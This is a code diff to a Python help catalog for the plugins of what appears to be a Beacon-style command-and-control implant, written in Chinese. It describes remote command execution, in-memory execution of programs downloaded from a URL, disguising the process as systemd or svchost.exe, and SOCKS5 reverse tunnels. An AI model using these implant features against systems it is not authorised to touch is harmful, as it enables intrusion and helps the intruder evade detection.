@@ -1,6 +1,9 @@
 from __future__ import annotations
 
+from pathlib import Path
 from typing import Any
+
+from .plugin_help_files import load_help_file, sidecar_path
 
 
 def _arg(name: str, description: str, required: bool = False) -> dict:
@@ -70,11 +73,11 @@ _COMMON_IMPLANT_SPECS: dict[str, dict] = {
         "只读操作。",
     ),
     "exec": _spec(
-        "在目标端执行系统命令。Linux 使用 /bin/bash -lc；Windows 优先在进程内处理常见内建命令，必要时直接 CreateProcess。",
-        "exec <命令>",
-        [_arg("command", "要执行的完整命令", True), _arg("timeout", "执行超时秒数"), _arg("shell", "Windows 可选 cmd 或 powershell")],
-        ["exec id", "exec uname -a"],
-        "高风险操作，会产生目标端命令执行结果；请确认目标与命令内容。",
+        "在目标端执行系统命令。Linux 使用 /bin/bash -lc；Windows 优先在进程内处理常见内建命令，其他程序按 Windows 命令行规则解析后直接 CreateProcess，也可显式指定 cmd 或 powershell。",
+        "{cmd} <命令>",
+        [_arg("command", "要执行的完整命令", True), _arg("timeout", "执行超时秒数"), _arg("shell", "Windows 执行方式：direct（默认）、cmd 或 powershell；也可在命令前写 --shell cmd|powershell")],
+        ["{cmd} id", "{short} whoami"],
+        "高风险操作，会产生目标端命令执行结果；Windows 的 shell 参数只在该平台生效，direct 模式不经过 cmd/PowerShell。",
     ),
     "find": _spec(
         "从指定目录递归查找名称匹配通配符的文件和目录，并限制返回数量。",
@@ -135,7 +138,7 @@ _COMMON_IMPLANT_SPECS: dict[str, dict] = {
     "memexec": _spec(
         "把可执行文件读入内存并执行，不把程序写入目标磁盘。Linux 使用匿名 memfd 执行 ELF；Windows 使用反射式 PE 加载器。",
         "{cmd} <本地路径|URL> [--timeout 60] [--argv ...]",
-        [_arg("path", "本地可执行文件路径"), _arg("url", "可下载可执行文件的 HTTP/HTTPS 地址"), _arg("mode", "path 或 url"), _arg("compression", "压缩方式：none/zlib/gzip"), _arg("argv", "传递给程序的命令行参数"), _arg("timeout", "执行超时秒数，默认 60"), _arg("max_bytes", "允许读取或下载的最大字节数")],
+        [_arg("path", "本地可执行文件路径"), _arg("url", "可下载可执行文件的 HTTP/HTTPS 地址"), _arg("mode", "path 或 url"), _arg("compression", "压缩方式：none/zlib/gzip"), _arg("argv", "传递给程序的命令行参数"), _arg("timeout", "执行超时秒数，默认 60；0 表示不限制，最大 86400"), _arg("max_bytes", "允许读取或下载的最大字节数")],
         ["{cmd} {dir}/program --timeout 30", "{cmd} --url http://server/program --argv \"--test\""],
         "高风险操作；文件管理页面的“内存执行”会自动生成一次性下载 URL 并调用本插件。",
     ),
@@ -182,18 +185,11 @@ _COMMON_IMPLANT_SPECS: dict[str, dict] = {
         "支持通过 {cmd} list 查看转发状态、{cmd} stop <id> 停止；审计风险等级为 R3。",
     ),
     "processhide": _spec(
-        "修改当前 Beacon 进程的显示名称，降低进程名暴露程度。Linux 修改 prctl comm、glibc 程序名和 argv[0]；Windows 修改控制台标题和 argv[0]。",
+        "合并后的当前 Beacon 进程隐藏/伪装插件。Linux 写入 /proc/self/comm、覆盖 /proc/self/cmdline argv 内存并更新 argv[0]，使 ps -ef 显示伪装名称而不是原始 Python 命令行；可选使用标准库 ctypes 增强 glibc 程序名，缺失 ctypes.CDLL 时自动回退到纯 /proc 实现。Windows 修改控制台标题和 argv[0]。",
         "{cmd} [新名称]",
-        [_arg("new_name", "希望显示的进程名称，省略时使用系统默认伪装名")],
-        ["{cmd} systemd", "{short} svchost.exe"],
-        "只修改当前 Beacon 进程身份，不改变磁盘文件名；Linux comm 名称最长约 15 字节。",
-    ),
-    "proxy": _spec(
-        "为服务端 SOCKS5 网关提供目标端反向会话，负责建立连接、读取、写入和关闭目标侧套接字。",
-        "{cmd}（由服务端代理网关内部调用）",
-        [_arg("op", "内部操作：open/read/write/close"), _arg("host", "open 时的目标主机"), _arg("port", "open 时的目标端口"), _arg("session_id", "会话 ID"), _arg("data_b64", "write 时的 Base64 数据"), _arg("size", "read 时最大读取字节数")],
-        ["proxy start 1080", "proxy info"],
-        "通常不需要手动执行本插件；终端使用 proxy start / proxy stop / proxy info 管理服务端 SOCKS5 网关。",
+        [_arg("new_name", "希望显示的进程名称，省略时使用 systemd（Windows 为 svchost.exe）")],
+        ["{cmd} systemd", "{short} systemd", "{cmd} [kworker/0:0]"],
+        "只修改当前进程显示身份，不修改磁盘文件；Linux comm 最长约 15 字节。ps -ef 仍会看到该进程，但显示伪装名称，不再暴露原始 Python 命令行。无第三方依赖。",
     ),
     "ps": _spec(
         "列出目标系统当前进程，包含 PID、父进程、进程名等基础信息。",
@@ -265,6 +261,13 @@ _COMMON_IMPLANT_SPECS: dict[str, dict] = {
         ["{cmd} --host 10.0.0.5 --port 9001 --protocol tcp", "{short} --url http://10.0.0.5:9002 --protocol http"],
         "变更会在后续回连生效；请确认新监听器已启动。",
     ),
+    "socks": _spec(
+        "在 Beacon 终端管理 SOCKS5 反向隧道长任务。执行 socks start 后，Beacon 会主动回连代理管理界面配置的隧道端口，并持续复用隧道池转发 SOCKS5 连接。",
+        "socks start | socks stop | socks status",
+        [],
+        ["socks start", "socks status", "socks stop"],
+        "socks 是终端内置命令；服务端 SOCKS5 监听、来源 IP 白名单、用户名密码、目标 Beacon 路由和活跃连接在“代理管理”界面配置。",
+    ),
     "upload": _spec(
         "把服务端文件管理中的文件下载并写入目标端指定路径，支持 SHA-256 校验和大小限制。",
         "upload <artifact_id> <目标路径>",
@@ -288,15 +291,7 @@ _COMMON_IMPLANT_SPECS: dict[str, dict] = {
     ),
 }
 
-_LINUX_ONLY_IMPLANT_SPECS = {
-    "masquerade": _spec(
-        "修改当前 Linux Beacon 进程的 prctl comm 名称和 glibc 程序名指针，达到进程伪装效果。",
-        "lmasquerade [新名称]",
-        [_arg("new_name", "希望显示的进程名称，省略时使用 systemd")],
-        ["lmasquerade systemd", "masquerade nginx"],
-        "只修改当前进程显示名称；comm 名称最长约 15 字节，不修改磁盘文件。",
-    ),
-}
+_LINUX_ONLY_IMPLANT_SPECS = {}
 
 _WINDOWS_OVERRIDES: dict[str, dict] = {
     "df": {
@@ -307,11 +302,11 @@ _WINDOWS_OVERRIDES: dict[str, dict] = {
         "notes": "只读操作。",
     },
     "exec": {
-        "summary": "在 Windows 目标端执行命令。常见 cmd 内建命令会直接在进程内处理，其余程序通过 CreateProcess 执行；只有显式指定 shell=cmd/powershell 时才调用 shell。",
-        "usage": "exec <命令> [--shell cmd|powershell]",
-        "args": [_arg("command", "要执行的完整命令", True), _arg("timeout", "执行超时秒数"), _arg("shell", "可选 shell：cmd 或 powershell")],
-        "examples": ["exec whoami", "wexec ipconfig"],
-        "notes": "高风险操作；默认不经过 cmd/PowerShell。",
+        "summary": "在 Windows 目标端执行命令。默认在进程内处理常见内建命令，其他程序按 Windows 命令行规则拆分后直接 CreateProcess；可使用 shell 参数或 --shell cmd|powershell 指定通过 cmd 或 PowerShell 执行。",
+        "usage": "wexec [--shell direct|cmd|powershell] [--timeout 秒] <命令>",
+        "args": [_arg("command", "要执行的完整命令", True), _arg("timeout", "执行超时秒数"), _arg("shell", "执行方式：direct（默认）、cmd、powershell；兼容 --shell=cmd|powershell")],
+        "examples": ["wexec whoami", "wexec C:\\Windows\\System32\\ipconfig.exe /all", "wexec --shell cmd dir C:\\", "wexec --shell powershell Get-ChildItem C:\\"],
+        "notes": "高风险操作；默认不经过 cmd/PowerShell。支持正反斜杠路径、%ENV%、$env:ENV 和带空格引号路径；管道/重定向等 shell 语法需要 --shell cmd 或 --shell powershell。",
     },
     "free": {
         "summary": "通过 Windows GlobalMemoryStatusEx 获取物理内存总量、可用内存和内存占用百分比。",
@@ -330,8 +325,8 @@ _WINDOWS_OVERRIDES: dict[str, dict] = {
     "memexec": {
         "summary": "把 EXE 可执行文件读入内存并通过反射式 PE 加载器在 Beacon 进程内执行，不把 EXE 写入目标磁盘，也不创建子进程。",
         "usage": "wmemexec <本地路径|URL> [--timeout 60] [--argv ...]",
-        "args": [_arg("path", "本地 EXE 路径"), _arg("url", "可下载 EXE 的 HTTP/HTTPS 地址"), _arg("mode", "path 或 url"), _arg("compression", "压缩方式：none/zlib/gzip"), _arg("argv", "传给程序的参数"), _arg("timeout", "执行超时秒数，默认 60"), _arg("max_bytes", "允许读取或下载的最大字节数")],
-        "examples": ["wmemexec C:\\Windows\\Temp\\program.exe --timeout 30", "wmemexec --url http://server/program.exe"],
+        "args": [_arg("path", "本地 EXE 路径"), _arg("url", "可下载 EXE 的 HTTP/HTTPS 地址"), _arg("mode", "path 或 url"), _arg("compression", "压缩方式：none/zlib/gzip"), _arg("argv", "传给程序的参数"), _arg("timeout", "执行超时秒数，默认 60；0 表示不限制，最大 86400"), _arg("max_bytes", "允许读取或下载的最大字节数")],
+        "examples": ["wmemexec C:\\Windows\\Temp\\program.exe --timeout 30", "wmemexec C:\\Windows\\Temp\\program.exe --argv \"--config C:\\temp\\a.json\""],
         "notes": "高风险操作；文件管理页面的“内存执行”会自动生成一次性下载 URL 并调用本插件。",
     },
     "netstat": {
@@ -490,20 +485,6 @@ BUILTIN_HELP = {
         ["upload file_xxxxxxxxx /tmp/file.bin"],
         "这是终端内置命令，通常无需直接调用 lupload/wupload。",
     ),
-    "proxy": _spec(
-        "管理服务端 SOCKS5 反向代理网关。Beacon 会通过内部代理插件建立目标侧连接。",
-        "proxy start <端口> [用户名] [密码] | proxy stop | proxy info",
-        [_arg("port", "SOCKS5 监听端口，默认 1080"), _arg("username", "可选代理用户名"), _arg("password", "可选代理密码")],
-        ["proxy start 1080", "proxy info", "proxy stop"],
-        "proxy start 中显式填写的端口会覆盖 config/proxy.json 中保存的端口，并写回配置；用户名可使用 socks:<BeaconID> 指定目标 Beacon。",
-    ),
-    "socks": _spec(
-        "proxy 命令的别名，用于启动、停止或查看服务端 SOCKS5 反向代理网关。",
-        "socks start <端口> | socks stop | socks info",
-        [],
-        ["socks start 1080", "socks info"],
-        "与 proxy 命令等价。",
-    ),
 }
 
 
@@ -556,8 +537,6 @@ def _build_catalog() -> dict[tuple[str, str], dict]:
     catalog: dict[tuple[str, str], dict] = {}
     for platform, prefix in (("linux", "l"), ("windows", "w")):
         for base, default_spec in _COMMON_IMPLANT_SPECS.items():
-            if platform == "windows" and base == "masquerade":
-                continue
             merged = dict(default_spec)
             if platform == "windows" and base in _WINDOWS_OVERRIDES:
                 merged.update(_WINDOWS_OVERRIDES[base])
@@ -575,7 +554,7 @@ def _build_catalog() -> dict[tuple[str, str], dict]:
 PLUGIN_HELP = _build_catalog()
 
 
-def get_plugin_help(kind: str, name: str, manifest: dict | None = None) -> dict:
+def _legacy_or_auto_help(kind: str, name: str, manifest: dict | None = None) -> dict:
     entry = PLUGIN_HELP.get((kind, name))
     if entry is not None:
         return {
@@ -602,6 +581,36 @@ def get_plugin_help(kind: str, name: str, manifest: dict | None = None) -> dict:
         "source": "auto_fallback",
         "delivered_to_beacon": False,
     }
+
+
+def get_plugin_help(kind: str, name: str, manifest: dict | None = None, plugin_path: Path | str | None = None) -> dict:
+    if plugin_path is None:
+        return _legacy_or_auto_help(kind, name, manifest)
+    expected_path = str(sidecar_path(plugin_path))
+    sidecar = load_help_file(plugin_path, manifest)
+    if sidecar and sidecar.get("valid") and isinstance(sidecar.get("document"), dict):
+        document = sidecar["document"]
+        return {
+            "summary": document.get("summary", ""),
+            "usage": document.get("usage", ""),
+            "args": list(document.get("args") or []),
+            "examples": list(document.get("examples") or []),
+            "notes": document.get("notes", ""),
+            "quick": list(document.get("quick") or []),
+            "source": "sidecar_help",
+            "help_source": "sidecar_help",
+            "help_path": sidecar.get("path") or expected_path,
+            "help_valid": True,
+            "delivered_to_beacon": False,
+        }
+    fallback = _legacy_or_auto_help(kind, name, manifest)
+    fallback["quick"] = []
+    fallback["help_source"] = fallback.get("source", "auto_fallback")
+    fallback["help_path"] = expected_path
+    fallback["help_valid"] = not bool(sidecar)
+    if sidecar and not sidecar.get("valid"):
+        fallback["help_error"] = sidecar.get("error", "invalid help file")
+    return fallback
 
 
 def command_aliases(meta: dict) -> list[str]:
